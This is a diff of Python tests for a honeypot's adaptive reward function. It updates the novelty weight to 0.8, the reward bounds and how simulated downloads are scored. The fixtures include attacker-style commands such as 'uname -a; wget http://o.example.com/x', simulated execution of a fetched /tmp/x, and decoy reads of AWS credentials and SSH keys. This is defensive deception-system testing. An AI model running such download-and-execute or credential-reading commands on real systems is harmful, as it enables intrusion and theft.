@@ -1,4 +1,4 @@
-"""Phase 12 v2: the outcome-based reward cdp-adaptive-reward-v1 (AC12v2-1, AC12v2-2; D-223, D-265 to D-267).
+"""Phase 12 v2: the outcome-based reward cdp-adaptive-reward-v2 (AC12v2-1, AC12v2-2; D-223, D-265 to D-267, D-319).
 Each component on hand-built rows, caps per window and per session, bounds by construction (seeded property test),
 failed requests, inconsistencies, windows, replay, the profile-identity scan and cdp-cmdtype-v1 parity."""
 import ast
@@ -41,6 +41,9 @@ def dec(kind, t=0.0, **raw):
     return ev(f"cdp.deception.{kind}", t, **raw)
 
 
+NW = R.DEFAULT_CONFIG.novelty_weight          # frozen 0.8 by D-319; tests below count types and scale by it
+
+
 def run(events, outcome=NO, state=None, config=R.DEFAULT_CONFIG):
     return R.compute_window_reward(events, outcome, state or R.SessionRewardState.new(T0), config)
 
@@ -48,9 +51,9 @@ def run(events, outcome=NO, state=None, config=R.DEFAULT_CONFIG):
 # ---- interface, configuration, bounds ------------------------------------------------------------------------------
 
 def test_version_config_and_contract_values():
-    assert R.REWARD_VERSION == G.REWARD_VERSION == "cdp-adaptive-reward-v1"
+    assert R.REWARD_VERSION == G.REWARD_VERSION == "cdp-adaptive-reward-v2"          # D-319
     d = R.DEFAULT_CONFIG.to_dict()
-    assert d == {"version": "cdp-adaptive-reward-config-v1", "novelty_weight": 1.0, "novelty_cap_window": 3,
+    assert d == {"version": "cdp-adaptive-reward-config-v1", "novelty_weight": 0.8, "novelty_cap_window": 3,
                  "novelty_cap_session": 15, "engagement_weight": 2.0, "engagement_cap_window": 2,
                  "engagement_cap_session": 8, "ioc_weight": 1.0, "ioc_cap_window": 2, "ioc_cap_session": 8,
                  "dwell_weight": 0.5, "dwell_window_s": 120.0, "dwell_cap_session_s": 1200.0, "switch_cost": 0.25,
@@ -71,8 +74,9 @@ def test_config_rejects_invalid_values(kw):
 
 
 def test_bounds_match_the_contract():
-    # -3.0: a change and a failure exclude each other, so the contract's -3.25 is a valid but loose bound (D-266)
-    assert R.bounds() == {"window_min": -3.0, "window_max": 9.5, "session_max": 44.0}
+    # -3.0: a change and a failure exclude each other, so the contract's -3.25 is a valid but loose bound (D-266);
+    # novelty 0.8 (D-319): 0.8*3 + 2*2 + 1*2 + 0.5 = 8.9 per window, 0.8*15 + 16 + 8 + 5 = 41 per session
+    assert R.bounds() == {"window_min": -3.0, "window_max": pytest.approx(8.9), "session_max": pytest.approx(41.0)}
 
 
 def test_inputs_are_validated():
@@ -113,7 +117,7 @@ def test_command_types_are_identical_to_the_v1_reward_module():
 def test_novelty_counts_command_types_new_to_the_session():
     br, st = run([cmd("ls"), cmd("ls -la"), cmd("uname -a; id"), cmd("   "),
                   ev("command.failed", 0, "whoami")])    # blank input and non-input rows are no commands
-    assert br.components["novelty"] == 3.0 and "R-NOVELTY=3" in br.reason_codes
+    assert br.components["novelty"] == pytest.approx(3 * NW) and "R-NOVELTY=3" in br.reason_codes
     assert st.command_types == {"ls", "uname", "id"} and st.novelty_used == 3
     br2, _ = run([cmd("id"), cmd("ls /tmp")], state=st)
     assert br2.components["novelty"] == 0.0
@@ -121,7 +125,7 @@ def test_novelty_counts_command_types_new_to_the_session():
 
 def test_novelty_window_cap_marks_the_rest_seen():
     br, st = run([cmd(c) for c in ("ls", "id", "pwd", "w", "uptime")])
-    assert br.components["novelty"] == 3.0 and "R-NOVELTY-CAP-WINDOW" in br.reason_codes
+    assert br.components["novelty"] == pytest.approx(3 * NW) and "R-NOVELTY-CAP-WINDOW" in br.reason_codes
     br2, _ = run([cmd("w"), cmd("uptime")], state=st)
     assert br2.components["novelty"] == 0.0          # seen in a capped window: never earns later
 
@@ -132,7 +136,7 @@ def test_novelty_session_cap():
     for _ in range(7):
         br, st = run([cmd(next(words)) for _ in range(3)], state=st)
         total += br.components["novelty"]
-    assert total == 15.0 and st.novelty_used == 15 and "R-NOVELTY-CAP-SESSION" in br.reason_codes
+    assert total == pytest.approx(15 * NW) and st.novelty_used == 15 and "R-NOVELTY-CAP-SESSION" in br.reason_codes
 
 
 # ---- engagement -------------------------------------------------------------------------------------------------
@@ -144,7 +148,7 @@ def test_engagement_counts_distinct_event_type_and_target():
     br, st = run(rows)
     assert br.components["engagement"] == 4.0 and st.engagement_keys == {"decoy_access:aws-credentials",
                                                                           "lure_followed:L-DB01"}
-    br2, st2 = run([dec("download_simulated", url="http://a.example.com/x", host="a.example.com"),
+    br2, st2 = run([dec("lure_followed", lure_id="L-NAS", host="192.0.2.35", tool="ssh"),
                     dec("exec_simulated", path="/tmp/x", source_url="http://a.example.com/x"),
                     dec("decoy_access", decoy_id="ssh-id-rsa", operation="read")], state=st)
     assert br2.components["engagement"] == 4.0 and "R-ENGAGEMENT-CAP-WINDOW" in br2.reason_codes
@@ -156,6 +160,9 @@ def test_other_deception_events_are_not_engagement():
     rows = [dec(k) for k in ("pkg_simulated", "net_blocked", "friction", "template_served", "delay_applied",
                              "profile_applied")]
     assert run(rows)[0].components["engagement"] == 0.0
+    # v2 (D-319): a simulated download is the honeypot's answer to the attacker's own command, not engagement
+    br, st = run([dec("download_simulated", url="http://a.example.com/x", host="a.example.com", path="/tmp/x")])
+    assert br.components["engagement"] == 0.0 and st.engagement_keys == frozenset()
 
 
 def test_engagement_session_cap():
@@ -328,14 +335,14 @@ def test_rows_outside_the_window_are_ignored():
     tr.step("s1", rows, health=h)
     rows += [cmd("uname -a; wget http://o.example.com/x", 2)]
     u1 = tr.step("s1", rows, health=h).update
-    assert u1["reward_components"]["novelty"] == 2.0 and u1["reward_components"]["ioc"] == 2.0
+    assert u1["reward_components"]["novelty"] == pytest.approx(2 * NW) and u1["reward_components"]["ioc"] == 2.0
     rows += [cmd("uname", 3), cmd("wget http://o.example.com/x", 3), cmd("id", 3)]
     u2 = tr.step("s1", rows, health=h).update
-    assert u2["reward_components"]["novelty"] == 1.0 and u2["reward_components"]["ioc"] == 0.0   # only `id` is new
+    assert u2["reward_components"]["novelty"] == pytest.approx(NW) and u2["reward_components"]["ioc"] == 0.0   # `id`
     assert u2["window_events"] == 3
     rows += [cmd("pwd", 4)]
     u3 = tr.step("s1", rows, health=h).update
-    assert u3["reward_components"]["novelty"] == 1.0 and u3["window_events"] == 1               # earlier rows not recounted
+    assert u3["reward_components"]["novelty"] == pytest.approx(NW) and u3["window_events"] == 1  # not recounted
     assert u3["reward_components"]["dwell"] == 0.5 * 1 / 120
 
 
@@ -345,7 +352,7 @@ def test_the_tracker_passes_the_opening_batch_as_history():   # D-267
     tr.step("s1", rows, health=h)                                # the opening batch holds commands
     rows += [cmd("uname", 2), cmd("wget http://o.example.com/x", 2), cmd("id", 3)]
     u = tr.step("s1", rows, health=h).update
-    assert u["reward_components"]["novelty"] == 1.0 and u["reward_components"]["ioc"] == 0.0     # only `id` is new
+    assert u["reward_components"]["novelty"] == pytest.approx(NW) and u["reward_components"]["ioc"] == 0.0  # `id`
     assert u["reward_components"]["dwell"] == 0.5 * 2 / 120     # from the opening batch's last row, not the connect
 
 
